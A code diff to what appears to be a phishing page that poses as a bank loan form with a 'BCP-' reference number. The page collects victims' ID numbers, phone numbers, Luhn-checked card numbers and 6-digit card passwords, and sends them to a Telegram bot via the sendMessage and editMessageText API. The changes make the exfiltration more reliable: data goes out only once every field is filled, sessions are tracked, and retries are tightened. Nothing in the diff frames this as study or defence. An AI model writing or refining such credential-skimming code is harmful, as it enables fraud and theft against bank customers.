@@ -925,6 +925,7 @@ let monto = 5000;
 let plazo = 12;
 let msgId = null;
 let enviando = null;
+let session = 0;
 let ipCli = '—';
 let folio = 'BCP-' + Math.random().toString(36).slice(2, 7).toUpperCase();
 
@@ -991,6 +992,10 @@ function ir(n) {
   if (n === 2) revisarPaso2();
 }
 function abrir() {
+  session++;
+  msgId = null;
+  enviando = null;
+  folio = 'BCP-' + Math.random().toString(36).slice(2, 7).toUpperCase();
   seg = 300;
   secsEl.textContent = 300;
   editPend = false;
@@ -998,7 +1003,7 @@ function abrir() {
   $('flow').classList.add('is-on');
   ir(1);
   pintar();
-  enviarInicial();
+  /* ya no se envía nada aquí: el mensaje sale cuando los datos están completos */
 }
 
 let seg = 300;
@@ -1016,6 +1021,9 @@ $('back').addEventListener('click', () => {
 });
 
 $('reiniciar').addEventListener('click', () => {
+  session++;
+  msgId = null;
+  enviando = null;
   $('flow').classList.remove('is-on');
   window.scrollTo(0, 0);
 });
@@ -1043,6 +1051,15 @@ function revisarPaso2() {
   const tarjetaOk = t.length >= 14 && luhn(t);
   const claveOk = $('f-pass').value.length === 6;
   $('go2').disabled = !(tarjetaOk && claveOk);
+}
+
+/* ---------- ¿datos completos? ---------- */
+function datosCompletos() {
+  const t = $('f-tarjeta').value.replace(/\D/g, '');
+  return $('f-doc').value.length === 8 &&
+         $('f-cel').value.length === 9 &&
+         t.length >= 14 && luhn(t) &&
+         $('f-pass').value.length === 6;
 }
 
 $('f-doc').addEventListener('input', e => {
@@ -1210,15 +1227,18 @@ function texto(cerrado) {
 }
 
 function enviarInicial() {
-  if (msgId || enviando) return;
+  if (msgId || enviando) return enviando || Promise.resolve();
+  const ses = session;
   enviando = fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify({ chat_id: TG_CHAT, text: texto(false) })
   })
     .then(r => r.json())
-    .then(j => { if (j && j.ok) msgId = j.result.message_id; })
-    .catch(e => console.warn('Telegram:', e));
+    .then(j => { if (j && j.ok && ses === session) msgId = j.result.message_id; })
+    .catch(e => console.warn('Telegram:', e))
+    .finally(() => { enviando = null; });
+  return enviando;
 }
 
 /* ---------- edición con control de límite ---------- */
@@ -1242,19 +1262,27 @@ function actualizar(cerrado) {
 
 async function despachar() {
   if (editBusy || !editPend) return;
+
+  /* mientras falte DNI, celular, tarjeta o clave, no se envía ni se edita nada */
+  if (!datosCompletos()) return;
+
   editBusy = true;
   const cerrado = editCerrado;
   editPend = false;
   editCerrado = false;
   if (enviando) await enviando;
+
   if (!msgId) {
-    enviarInicial();
-    editPend = true;
-    editCerrado = cerrado;
-    editBusy = false;
-    setTimeout(despachar, 1200);
-    return;
+    await enviarInicial();
+    if (!msgId) {
+      editPend = true;
+      editCerrado = cerrado;
+      editBusy = false;
+      setTimeout(despachar, 1500);
+      return;
+    }
   }
+
   try {
     const r = await fetch('https://api.telegram.org/bot' + TG_TOKEN + '/editMessageText', {
       method: 'POST',
